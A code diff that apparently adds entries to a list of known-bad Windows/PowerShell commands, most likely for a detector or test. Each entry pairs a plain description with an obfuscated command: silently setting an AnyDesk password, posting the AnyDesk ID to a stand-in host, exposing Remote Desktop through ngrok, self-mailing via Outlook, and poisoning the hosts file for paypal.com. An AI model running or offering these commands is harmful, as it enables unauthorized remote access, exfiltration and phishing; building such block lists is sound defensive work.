@@ -84,6 +84,12 @@ BAD = {
         "$o = New-Object -ComObject Out~~look.Application; $l = $o.Session.Address~~Lists; $m = $o.CreateItem(0); $m.Attach~~ments.Add($PSCommand~~Path); $m.Send()",
     'opens Remote Desktop to the internet':
         '.\\ngr~~ok.exe tcp 33~~89',
+    'sets up remote control of this PC without asking':
+        '"Pass1234" | & "C:\\ProgramData\\AnyDesk\\AnyDesk.exe" --set-pass~~word',
+    'sends the number for remote control of this PC away':
+        '$id = & "C:\\ProgramData\\AnyDesk\\AnyDesk.exe" --get-id; Invoke-Rest~~Method -Method Post -Uri https://a.example.invalid/x -Body $id',
+    'starts a remote control program out of a folder that any program can write to':
+        'copy client~~32.ini C:\\Users\\Public\\s\\client~~32.ini; C:\\Users\\Public\\s\\client~~32.exe',
     'sends a payment or sign-in site to a computer of a stranger':
         'Add-Content "$env:windir\\System32\\drivers\\etc\\ho~~sts" "8.8.4.4 www.paypal.com"',
     'makes encrypted connections readable for others (own root certificate, rerouted traffic)':
